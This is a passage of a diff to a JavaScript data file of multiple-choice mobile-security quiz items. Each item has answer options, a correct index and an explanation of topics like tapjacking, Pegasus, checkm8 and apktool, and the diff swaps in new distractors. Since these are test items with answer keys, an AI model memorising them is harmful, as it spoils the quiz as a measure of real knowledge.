-     "origin": "description",
-     "note": "Smishing mimics legitimate bank alerts, package delivery notifications, or security verification codes via text message. Clicking the link downloads malicious APK droppers or routes victims to credential harvesting web pages designed to bypass two-factor SMS OTP verification."
+     ]
     },
     {
      "number": 47,
@@ -22274,14 +24324,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android attack technique exploits the SYSTEM_ALERT_WINDOW permission to display an invisible or deceptive overlay screen on top of a legitimate banking app to capture touch inputs and credentials?"
      ],
      "options": [
-      "No Encryption/Weak Encryption",
-      "Rogue Access Points",
-      "OS Command Execution",
+      "APK Repackaging Attack",
+      "Intent Sniffing Attack",
+      "Clickjacking through a malicious website iframe",
       "Tapjacking / Screen Overlay Attack"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Tapjacking renders a malicious transparent activity over a legitimate banking or administrative prompt. When the user taps what appears to be a benign button (e.g., in a game), the touch event passes through to the underlying application, authorizing financial transactions or granting device administrator privileges."
+     "note": "Tapjacking renders a malicious transparent activity over a legitimate banking or administrative prompt. When the user taps what appears to be a benign button (e.g., in a game), the touch event passes through to the underlying application, authorizing financial transactions or granting device administrator privileges.",
+     "id_options": [
+      "No Encryption/Weak Encryption",
+      "Rogue Access Points",
+      "OS Command Execution",
+      "Tapjacking / Screen Overlay Attack"
+     ]
     },
     {
      "number": 48,
@@ -22290,14 +24346,20 @@ window.DESCRIPTION_SOURCE = {
       "What zero-click mobile spyware suite developed by NSO Group exploits zero-day iMessage vulnerabilities (such as FORCEDENTRY) to compromise iOS devices without any user interaction?"
      ],
      "options": [
-      "SMS Phishing (Smishing)",
-      "Baseband Attacks",
-      "M5 — Insufficient Cryptography",
+      "FinFisher Desktop Spyware",
+      "Zeus Banking Trojan",
+      "Agent Smith Adware",
       "Pegasus Spyware"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Pegasus uses zero-click exploits targeting image parsing libraries (like CoreGraphics JBIG2 decoding) in Apple iMessage to achieve kernel code execution. Once installed, it silently activates the microphone and camera, intercepts encrypted WhatsApp/Signal messages, tracks GPS coordinates, and exfiltrates passwords."
+     "note": "Pegasus uses zero-click exploits targeting image parsing libraries (like CoreGraphics JBIG2 decoding) in Apple iMessage to achieve kernel code execution. Once installed, it silently activates the microphone and camera, intercepts encrypted WhatsApp/Signal messages, tracks GPS coordinates, and exfiltrates passwords.",
+     "id_options": [
+      "SMS Phishing (Smishing)",
+      "Baseband Attacks",
+      "M5 — Insufficient Cryptography",
+      "Pegasus Spyware"
+     ]
     },
     {
      "number": 49,
@@ -22645,14 +24707,20 @@ window.DESCRIPTION_SOURCE = {
       "What file in an Android Application Package (APK) specifies application component declarations (Activities, Services, Receivers), granted permissions, and minimum API level requirements?"
      ],
      "options": [
+      "classes.dex",
+      "AndroidManifest.xml",
+      "resources.arsc",
+      "build.gradle"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "AndroidManifest.xml is the essential control file declaring app permissions, exported components, and hardware feature requirements.",
+     "id_options": [
       "Play Integrity API / SafetyNet",
       "AndroidManifest.xml",
       "Bluebugging",
       "Simjacker"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "AndroidManifest.xml is the essential control file declaring app permissions, exported components, and hardware feature requirements."
+     ]
     },
     {
      "number": 72,
@@ -22661,14 +24729,20 @@ window.DESCRIPTION_SOURCE = {
       "What dedicated isolated hardware coprocessor on iOS devices manages biometric data (Touch ID / Face ID) and cryptographic keys independently from the primary application processor?"
      ],
      "options": [
+      "Baseband Processor",
+      "Secure Enclave Processor (SEP)",
+      "Application Processor TrustZone Browser",
+      "Motion Coprocessor"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Apple's Secure Enclave Processor (SEP) is a hardware-based key manager isolated from the main CPU to protect biometric and key data.",
+     "id_options": [
       "Bluebugging",
       "BYOD (Bring Your Own Device)",
       "Secure Enclave Processor (SEP)",
       "M6 — Insecure Authorization"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Apple's Secure Enclave Processor (SEP) is a hardware-based key manager isolated from the main CPU to protect biometric and key data."
+     ]
     },
     {
      "number": 73,
@@ -22677,14 +24751,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android OS security architecture feature enforces strict process isolation by assigning a unique Linux user ID (UID) to each installed application?"
      ],
      "options": [
+      "Full-Disk Encryption",
+      "Application Sandbox",
+      "Verified Boot",
+      "SELinux Permissive Mode"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The Android Application Sandbox uses Linux kernel UID separation to isolate app memory and filesystem storage from other apps.",
+     "id_options": [
       "BYOD (Bring Your Own Device)",
       "Application Sandbox",
       "M6 — Insecure Authorization",
       "M3 — Insecure Communication"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Android Application Sandbox uses Linux kernel UID separation to isolate app memory and filesystem storage from other apps."
+     ]
     },
     {
      "number": 74,
@@ -22693,14 +24773,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source, automated framework performs comprehensive static and dynamic security analysis of Android (APK), iOS (IPA), and Windows mobile application packages?"
      ],
      "options": [
+      "MobSF (Mobile Security Framework)",
+      "Wireshark",
+      "Apktool",
+      "Drozer Lite"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "MobSF is an automated all-in-one mobile application security assessment framework for static and dynamic analysis.",
+     "id_options": [
       "Application Sandbox",
       "HaLow",
       "Android Runtime (ART)",
       "MobSF (Mobile Security Framework)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "MobSF is an automated all-in-one mobile application security assessment framework for static and dynamic analysis."
+     ]
     },
     {
      "number": 75,
@@ -22709,14 +24795,20 @@ window.DESCRIPTION_SOURCE = {
       "What mobile security practice hardcodes the expected server SSL/TLS public key certificate inside the app binary to block MitM network interception attempts?"
      ],
      "options": [
+      "Certificate Transparency Logging",
+      "Self-Signed Certificate Acceptance",
+      "SSL / TLS Certificate Pinning",
+      "HTTP Strict Transport Security Header"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Certificate Pinning forces the mobile app to accept only pre-defined server certificates or public keys, blocking MitM proxies.",
+     "id_options": [
       "Secure Enclave Processor (SEP)",
       "HaLow",
       "Untethered jailbreaking",
       "SSL / TLS Certificate Pinning"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Certificate Pinning forces the mobile app to accept only pre-defined server certificates or public keys, blocking MitM proxies."
+     ]
     },
     {
      "number": 76,
@@ -22725,14 +24817,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android build tool feature (integrated into R8/ProGuard) renames classes, fields, and methods with obscure characters to hinder reverse engineering?"
      ],
      "options": [
+      "Code Signing",
+      "APK Alignment (zipalign)",
+      "Code Obfuscation",
+      "Resource Shrinking"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "ProGuard/R8 obfuscation renames symbols to meaningless characters, making decompiled Java code difficult to comprehend.",
+     "id_options": [
       "M9 — Reverse Engineering",
       "Code Obfuscation",
       "AndroidManifest.xml",
       "Play Integrity API / SafetyNet"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "ProGuard/R8 obfuscation renames symbols to meaningless characters, making decompiled Java code difficult to comprehend."
+     ]
     },
     {
      "number": 77,
@@ -22741,14 +24839,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android command-line utility (adb shell) allows penetration testers to interact directly with an connected Android emulator or physical device over USB?"
      ],
      "options": [
+      "Logcat Viewer",
+      "Android Asset Packaging Tool (AAPT)",
+      "Android Debug Bridge (ADB)",
+      "Fastboot"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "ADB (Android Debug Bridge) is the official versatile command-line tool used to communicate with Android devices.",
+     "id_options": [
       "Bluebugging",
       "Hex Editor Neo",
       "AndroidManifest.xml",
       "Android Debug Bridge (ADB)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "ADB (Android Debug Bridge) is the official versatile command-line tool used to communicate with Android devices."
+     ]
     },
     {
      "number": 78,
@@ -22757,14 +24861,20 @@ window.DESCRIPTION_SOURCE = {
       "What secure storage mechanism provided by iOS operating systems encrypts sensitive items like passwords, keys, and auth tokens using hardware-backed keys?"
      ],
      "options": [
+      "Core Data SQLite Cache",
+      "iOS Keychain Services",
+      "Property List (plist) Files",
+      "NSUserDefaults"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "iOS Keychain Services provides a secure encrypted repository for sensitive small pieces of data (keys, passwords).",
+     "id_options": [
       "Click-jacking",
       "iOS Keychain Services",
       "AndroidManifest.xml",
       "M1 — Improper Platform Usage"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "iOS Keychain Services provides a secure encrypted repository for sensitive small pieces of data (keys, passwords)."
+     ]
     },
     {
      "number": 79,
@@ -22774,13 +24884,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Objection",
-      "Android Debug Bridge (ADB)",
-      "Bluebugging",
-      "SSL / TLS Certificate Pinning"
+      "Drozer",
+      "MobSF",
+      "Apktool"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Objection is a mobile runtime exploration toolkit powered by Frida that allows inspection of mobile app security states interactively."
+     "note": "Objection is a mobile runtime exploration toolkit powered by Frida that allows inspection of mobile app security states interactively.",
+     "id_options": [
+      "Objection",
+      "Android Debug Bridge (ADB)",
+      "Bluebugging",
+      "SSL / TLS Certificate Pinning"
+     ]
     },
     {
      "number": 80,
@@ -22789,14 +24905,20 @@ window.DESCRIPTION_SOURCE = {
       "What iOS boot step verifies the digital signature of the Low-Level Bootloader (LLB) directly from hardware-bound read-only memory during startup?"
      ],
      "options": [
-      "M1: Insecure Data Storage / Insecure Credential Storage",
-      "Hardware-backed Key Isolation / TEE (Trusted Execution Environment)",
-      "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack",
+      "iBoot",
+      "SpringBoard",
+      "iOS Kernel",
       "Boot ROM (Implicitly trusted hardware root of trust)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "The Boot ROM is the first code executed during an iOS boot, burned into hardware silicon, forming the immutable root of trust."
+     "note": "The Boot ROM is the first code executed during an iOS boot, burned into hardware silicon, forming the immutable root of trust.",
+     "id_options": [
+      "M1: Insecure Data Storage / Insecure Credential Storage",
+      "Hardware-backed Key Isolation / TEE (Trusted Execution Environment)",
+      "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack",
+      "Boot ROM (Implicitly trusted hardware root of trust)"
+     ]
     },
     {
      "number": 81,
@@ -22805,14 +24927,20 @@ window.DESCRIPTION_SOURCE = {
       "What centralized enterprise technology enables IT administrators to enforce security policies, remote wipe lost devices, and manage corporate applications on employee mobile devices?"
      ],
      "options": [
+      "Virtual Private Network (VPN)",
+      "Mobile Device Management (MDM)",
+      "Mobile Application Store (MAS)",
+      "Network Intrusion Detection System (NIDS)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "MDM solutions (e.g., Microsoft Intune, VMware Workspace ONE) provide remote administration and security policy enforcement for enterprise mobile fleets.",
+     "id_options": [
       "M6 — Insecure Authorization",
       "Secure Enclave Processor (SEP)",
       "Mobile Device Management (MDM)",
       "M9 — Reverse Engineering"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "MDM solutions (e.g., Microsoft Intune, VMware Workspace ONE) provide remote administration and security policy enforcement for enterprise mobile fleets."
+     ]
     },
     {
      "number": 82,
@@ -22821,14 +24949,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android runtime environment replaced the legacy Dalvik Virtual Machine starting in Android 5.0, compiling DEX bytecode into native machine code Ahead-Of-Time (AOT)?"
      ],
      "options": [
+      "Java Virtual Machine (JVM)",
+      "Common Language Runtime (CLR)",
+      "Native Development Kit (NDK)",
+      "Android Runtime (ART)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "ART replaced Dalvik, using Ahead-Of-Time (AOT) and Just-In-Time (JIT) compilation to execute Android applications natively.",
+     "id_options": [
       "Android Runtime (ART)",
       "Code Obfuscation",
       "Bluebugging",
       "Secure Enclave Processor (SEP)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "ART replaced Dalvik, using Ahead-Of-Time (AOT) and Just-In-Time (JIT) compilation to execute Android applications natively."
+     ]
     },
     {
      "number": 83,
@@ -22837,14 +24971,20 @@ window.DESCRIPTION_SOURCE = {
       "What file format is used for compiled iOS executable application packages?"
      ],
      "options": [
+      ".apk",
+      ".ipa",
+      ".app.zip",
+      ".xap"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": ".ipa (iOS App Store Package) is the archive file format used to distribute iOS applications.",
+     "id_options": [
       ".ipa",
       "Bluebugging",
       "Objection",
       "apktool (apktool d app.apk)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": ".ipa (iOS App Store Package) is the archive file format used to distribute iOS applications."
+     ]
     },
     {
      "number": 84,
@@ -22853,14 +24993,20 @@ window.DESCRIPTION_SOURCE = {
       "What term describes an enterprise policy where employees bring their personal smartphones to work and access corporate networks and emails?"
      ],
      "options": [
+      "CYOD (Choose Your Own Device)",
+      "BYOD (Bring Your Own Device)",
+      "COPE (Corporate Owned, Personally Enabled)",
+      "COBO (Corporate Owned, Business Only)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "BYOD policies allow employees to use personal mobile devices for workplace tasks.",
+     "id_options": [
       "AndroidManifest.xml",
       "BYOD (Bring Your Own Device)",
       "Code Obfuscation",
       "Jadx"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "BYOD policies allow employees to use personal mobile devices for workplace tasks."
+     ]
     },
     {
      "number": 85,
@@ -22869,14 +25015,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android KeyStore feature ensures that cryptographic keys generated by an application cannot be extracted or exported in cleartext from the device hardware?"
      ],
      "options": [
-      "M1: Insecure Data Storage / Insecure Credential Storage",
-      "Boot ROM (Implicitly trusted hardware root of trust)",
-      "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack",
+      "Base64 Key Encoding",
+      "Software Key Caching in SharedPreferences",
+      "APK Signature Scheme",
       "Hardware-backed Key Isolation / TEE (Trusted Execution Environment)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Android KeyStore uses the hardware TEE / StrongBox to generate and store keys that never leave secure hardware memory."
+     "note": "Android KeyStore uses the hardware TEE / StrongBox to generate and store keys that never leave secure hardware memory.",
+     "id_options": [
+      "M1: Insecure Data Storage / Insecure Credential Storage",
+      "Boot ROM (Implicitly trusted hardware root of trust)",
+      "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack",
+      "Hardware-backed Key Isolation / TEE (Trusted Execution Environment)"
+     ]
     },
     {
      "number": 86,
@@ -22885,14 +25037,20 @@ window.DESCRIPTION_SOURCE = {
       "Which tool allows penetration testers to view decompiled DEX files formatted directly into human-readable Java source code syntax?"
      ],
      "options": [
+      "Frida",
+      "Jadx",
+      "ADB",
+      "Apktool"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Jadx decompiles Android DEX and APK files into readable Java source files.",
+     "id_options": [
       "Spyic",
       "Jadx",
       "SMiShing",
       "AndroidManifest.xml"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Jadx decompiles Android DEX and APK files into readable Java source files."
+     ]
     },
     {
      "number": 87,
@@ -22901,14 +25059,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability occurs when a mobile app stores sensitive user authentication tokens in an unencrypted SQLite database in /data/data/com.example.app/databases/?"
      ],
      "options": [
+      "Insecure Network Communication",
+      "Reverse Engineering",
+      "Insecure Local Data Storage",
+      "Insufficient Transport Layer Protection"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Storing sensitive tokens in cleartext SQLite files allows malware or rooted users to extract credentials easily.",
+     "id_options": [
       "Play Integrity API / SafetyNet",
       "Bluebugging",
       "Insecure Local Data Storage",
       "Framing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Storing sensitive tokens in cleartext SQLite files allows malware or rooted users to extract credentials easily."
+     ]
     },
     {
      "number": 88,
@@ -22917,14 +25081,20 @@ window.DESCRIPTION_SOURCE = {
       "What Android framework API verifies device integrity, checking whether a device is rooted, running a custom ROM, or infected with known malware?"
      ],
      "options": [
+      "Android Keystore API",
+      "Network Security Configuration",
+      "Biometric Prompt API",
+      "Play Integrity API / SafetyNet"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Google's Play Integrity API (formerly SafetyNet) checks hardware and software integrity to verify device state.",
+     "id_options": [
       "Android Runtime (ART)",
       "Hex Editor Neo",
       "Play Integrity API / SafetyNet",
       "SSL / TLS Certificate Pinning"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Google's Play Integrity API (formerly SafetyNet) checks hardware and software integrity to verify device state."
+     ]
     },
     {
      "number": 89,
@@ -22933,14 +25103,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the file that determines the basic configuration (specifically activities, services, broadcast receivers, etc.) in an Android application?"
      ],
      "options": [
+      "resources.asrc",
+      "APK.info",
+      "AndroidManifest.xml",
+      "classes.dex"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The AndroidManifest.xml file contains information of your package, including components of the appliance like activities, services, broadcast receivers, content providers etc. It performs another tasks also: - It's responsible to guard the appliance to access any protected parts by providing the permissions. - It also declares the android api that the appliance goes to use. - It lists the instrumentation classes.",
+     "id_options": [
       "M7 — Client Code Quality",
       "JADX (JADX-GUI)",
       "Simjacker",
       "AndroidManifest.xml"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The AndroidManifest.xml file contains information of your package, including components of the appliance like activities, services, broadcast receivers, content providers etc. It performs another tasks also: - It's responsible to guard the appliance to access any protected parts by providing the permissions. - It also declares the android api that the appliance goes to use. - It lists the instrumentation classes."
+     ]
     },
     {
      "number": 90,
@@ -22949,14 +25125,20 @@ window.DESCRIPTION_SOURCE = {
       "Which iOS jailbreaking technique patches the kernel during the device boot so that it becomes jailbroken after each successive reboot?"
      ],
      "options": [
+      "Semi-tethered jailbreaking",
+      "Tethered jailbreaking",
+      "Untethered jailbreaking",
+      "Semi-untethered jailbreaking"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "An untethered jailbreak stays after the iPhone restarts: the device boots jailbroken on its own, without connecting to a computer again.",
+     "id_options": [
       "M4 — Insecure Authentication",
       "Hex Editor Neo",
       "Untethered jailbreaking",
       "Bluebugging"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "An untethered jailbreak stays after the iPhone restarts: the device boots jailbroken on its own, without connecting to a computer again."
+     ]
     },
     {
      "number": 91,
@@ -22965,14 +25147,20 @@ window.DESCRIPTION_SOURCE = {
       "What advanced Bluetooth attack gives an attacker full remote control of a target device's phone capabilities, enabling unauthorized phone calls, eavesdropping, and message forwarding?"
      ],
      "options": [
+      "Bluesnarfing",
+      "Bluejacking",
+      "Bluebugging",
+      "BluePrinting"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Bluebugging exploits firmware flaws in older Bluetooth implementations to establish an unauthorized RFCOMM serial channel, giving the attacker access to AT modem commands. The attacker can then dial phone numbers, intercept calls, send SMS messages, and activate the device microphone without user awareness.",
+     "id_options": [
       "Android Runtime (ART)",
       "BYOD (Bring Your Own Device)",
       "Bluebugging",
       "Framing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Bluebugging exploits firmware flaws in older Bluetooth implementations to establish an unauthorized RFCOMM serial channel, giving the attacker access to AT modem commands. The attacker can then dial phone numbers, intercept calls, send SMS messages, and activate the device microphone without user awareness."
+     ]
     },
     {
      "number": 92,
@@ -22981,14 +25169,20 @@ window.DESCRIPTION_SOURCE = {
       "What process in the Android operating system acts as the base daemon from which all application processes and virtual runtime environments are forked?"
      ],
      "options": [
+      "Zygote",
+      "init-service",
+      "System Server",
+      "SurfaceFlinger"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The Zygote daemon is launched during Linux kernel initialization. It preloads core Android framework classes and native libraries into memory. When an application is launched, Zygote forks a new copy of its process, providing instant startup times and isolated sandbox memory for Dalvik/ART virtual machine execution.",
+     "id_options": [
       "Simjacker",
       "MobSF (Mobile Security Framework)",
       "Zygote",
       "M7 — Client Code Quality"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The Zygote daemon is launched during Linux kernel initialization. It preloads core Android framework classes and native libraries into memory. When an application is launched, Zygote forks a new copy of its process, providing instant startup times and isolated sandbox memory for Dalvik/ART virtual machine execution."
+     ]
     },
     {
      "number": 93,
@@ -22997,14 +25191,20 @@ window.DESCRIPTION_SOURCE = {
       "What core hardware security coprocessor inside modern Apple iOS devices handles biometric authentication (Face ID/Touch ID) and cryptographic key generation independently of the main application processor?"
      ],
      "options": [
+      "Motion Coprocessor",
+      "Neural Engine",
+      "Baseband Processor",
+      "Secure Enclave Processor (SEP)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The Secure Enclave is a dedicated ARM-based security coprocessor with its own encrypted memory and boot ROM. It executes its own microkernel (sepOS) and manages AES hardware encryption keys and biometric processing. Even if the main iOS kernel is compromised, memory inside the Secure Enclave cannot be read.",
+     "id_options": [
       "Secure Enclave Processor (SEP)",
       "Framing",
       "Code Obfuscation",
       "Spyic"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The Secure Enclave is a dedicated ARM-based security coprocessor with its own encrypted memory and boot ROM. It executes its own microkernel (sepOS) and manages AES hardware encryption keys and biometric processing. Even if the main iOS kernel is compromised, memory inside the Secure Enclave cannot be read."
+     ]
     },
     {
      "number": 94,
@@ -23013,14 +25213,20 @@ window.DESCRIPTION_SOURCE = {
       "What configuration file in an Android Application Package (APK) defines declared permissions, exported components, intent filters, and min/target SDK versions?"
      ],
      "options": [
+      "build.gradle",
+      "resources.arsc",
+      "AndroidManifest.xml",
+      "classes.dex"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "AndroidManifest.xml is the central security declaration file required in every Android app. Security auditors inspect it to identify exported components (android:exported=\"true\"), misconfigured custom permissions, debuggable flags (android:debuggable=\"true\"), and insecure intent filters.",
+     "id_options": [
       "Spyic",
       "AndroidManifest.xml",
       ".ipa",
       "SSL / TLS Certificate Pinning"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "AndroidManifest.xml is the central security declaration file required in every Android app. Security auditors inspect it to identify exported components (android:exported=\"true\"), misconfigured custom permissions, debuggable flags (android:debuggable=\"true\"), and insecure intent filters."
+     ]
     },
     {
      "number": 95,
@@ -23029,14 +25235,20 @@ window.DESCRIPTION_SOURCE = {
       "What permanent, unpatchable hardware vulnerability in the bootrom of Apple A5 to A11 chips enabled the checkm8 exploit and palera1n jailbreak?"
      ],
      "options": [
+      "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack",
+      "Heap overflow in the Safari JavaScript engine",
+      "Weak signature check in the App Store installer",
+      "SQL injection flaw in the iMessage database"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Because bootrom code is burned directly into read-only silicon during hardware manufacturing, it cannot be patched via software updates. The checkm8 exploit leverages an interface request race condition in DFU mode to execute arbitrary code before iOS kernel code signing verification takes place.",
+     "id_options": [
       "Hardware-backed Key Isolation / TEE (Trusted Execution Environment)",
       "M1: Insecure Data Storage / Insecure Credential Storage",
       "Boot ROM (Implicitly trusted hardware root of trust)",
       "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Because bootrom code is burned directly into read-only silicon during hardware manufacturing, it cannot be patched via software updates. The checkm8 exploit leverages an interface request race condition in DFU mode to execute arbitrary code before iOS kernel code signing verification takes place."
+     ]
     },
     {
      "number": 96,
@@ -23045,14 +25257,20 @@ window.DESCRIPTION_SOURCE = {
       "According to the OWASP Mobile Top 10, what vulnerability category involves storing unencrypted credentials, authentication tokens, or personal identifiable information in SQLite databases or SharedPreferences?"
      ],
      "options": [
+      "M1: Insecure Data Storage / Insecure Credential Storage",
+      "M3: Insecure Communication",
+      "M4: Insecure Authentication",
+      "M7: Poor Code Quality"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Mobile developers frequently store sensitive data in plaintext files within the application's private directory (e.g., /data/data/<package_name>/shared_prefs/). On rooted devices, via backup extraction, or through local file inclusion flaws, attackers can trivially read plaintext credentials and API tokens.",
+     "id_options": [
       "Hardware-backed Key Isolation / TEE (Trusted Execution Environment)",
       "Use-After-Free flaw in the USB Device Firmware Upgrade (DFU) bootrom stack",
       "Boot ROM (Implicitly trusted hardware root of trust)",
       "M1: Insecure Data Storage / Insecure Credential Storage"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Mobile developers frequently store sensitive data in plaintext files within the application's private directory (e.g., /data/data/<package_name>/shared_prefs/). On rooted devices, via backup extraction, or through local file inclusion flaws, attackers can trivially read plaintext credentials and API tokens."
+     ]
     },
     {
      "number": 97,
@@ -23061,14 +25279,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line tool is used by penetration testers to decompile an Android APK into readable Smali assembly code, decode binary XML files, and rebuild the application after patching?"
      ],
      "options": [
+      "apktool (apktool d app.apk)",
+      "jadx (jadx -d out app.apk)",
+      "zipalign (zipalign -v 4 app.apk)",
+      "adb (adb pull app.apk)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "apktool decodes compiled Android resources (such as resources.arsc and AndroidManifest.xml) back to their original XML form and disassembles classes.dex into Smali bytecode. Security analysts can edit the Smali code (e.g., to bypass root detection or certificate pinning) and recompile it using apktool b.",
+     "id_options": [
       "Framing",
       "Android Runtime (ART)",
       "M4 — Insecure Authentication",
       "apktool (apktool d app.apk)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "apktool decodes compiled Android resources (such as resources.arsc and AndroidManifest.xml) back to their original XML form and disassembles classes.dex into Smali bytecode. Security analysts can edit the Smali code (e.g., to bypass root detection or certificate pinning) and recompile it using apktool b."
+     ]
     },
     {
      "number": 98,
@@ -23077,14 +25301,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source GUI and command-line reverse engineering tool decompiles Dalvik Executable (.dex) files directly into readable Java source code?"
      ],
      "options": [
+      "Frida",
+      "JADX (JADX-GUI)",
+      "Ghidra Server",
+      "apktool (Smali only)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Unlike tools that require converting DEX to JAR first (like dex2jar + JD-GUI), JADX directly decompiles Dalvik bytecode into clean, decompiled Java source code with support for resource mapping, syntax highlighting, de-obfuscation, and cross-reference searching.",
+     "id_options": [
       "Click-jacking",
       "Secure Enclave Processor (SEP)",
       "M1 — Improper Platform Usage",
       "JADX (JADX-GUI)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Unlike tools that require converting DEX to JAR first (like dex2jar + JD-GUI), JADX directly decompiles Dalvik bytecode into clean, decompiled Java source code with support for resource mapping, syntax highlighting, de-obfuscation, and cross-reference searching."
+     ]
     },
     {
      "number": 99,
@@ -23093,14 +25323,20 @@ window.DESCRIPTION_SOURCE = {
       "What security control is used by mobile developers to prevent man-in-the-middle proxy tools (like Burp Suite) from intercepting HTTPS traffic by hardcoding the server's public key or certificate inside the app?"
      ],
      "options": [
+      "Root Detection",
+      "HTTP Strict Transport Security",
+      "Code Obfuscation",
+      "SSL / TLS Certificate Pinning"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Certificate pinning bypasses the device's trusted Certificate Authority (CA) store by validating the remote web server's certificate against a cryptographic hash or public key bundled inside the app. Intercepting proxies with custom root CA certificates are rejected unless the pinning logic is hooked and neutralized at runtime.",
+     "id_options": [
       "HaLow",
       "SSL / TLS Certificate Pinning",
       "Untethered jailbreaking",
       "Agent smith attack"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Certificate pinning bypasses the device's trusted Certificate Authority (CA) store by validating the remote web server's certificate against a cryptographic hash or public key bundled inside the app. Intercepting proxies with custom root CA certificates are rejected unless the pinning logic is hooked and neutralized at runtime."
+     ]
     },
     {
      "number": 100,
@@ -23700,14 +25936,20 @@ window.DESCRIPTION_SOURCE = {
       "What automated open-source mobile application testing framework performs static analysis, dynamic analysis, and malware assessment on Android, iOS, and Windows apps?"
      ],
      "options": [
+      "Drozer Agent",
+      "Wireshark",
+      "Mobile Security Framework (MobSF)",
+      "Burp Collaborator"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "MobSF is an automated all-in-one framework that analyzes APK, IPA, and source code files. It scans for hardcoded secrets, misconfigured permissions, weak cryptography, insecure network communications, and performs dynamic runtime behavioral analysis inside Android emulators.",
+     "id_options": [
       "Norton Security for iOS",
       "Malwarebytes Security",
       "Mobile Security Framework (MobSF)",
       "Comodo Mobile Security"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "MobSF is an automated all-in-one framework that analyzes APK, IPA, and source code files. It scans for hardcoded secrets, misconfigured permissions, weak cryptography, insecure network communications, and performs dynamic runtime behavioral analysis inside Android emulators."
+     ]
     },
     {
      "number": 140,
@@ -23716,14 +25958,20 @@ window.DESCRIPTION_SOURCE = {
       "What dynamic binary instrumentation toolkit allows security researchers to inject custom JavaScript scripts into running Android and iOS app processes to hook functions, modify returns, and bypass root detection in real time?"
      ],
      "options": [
+      "Frida",
+      "Apktool",
+      "JADX",
+      "Wireshark"
+     ],
+     "correct_index": 0,
+     "origin": "description",
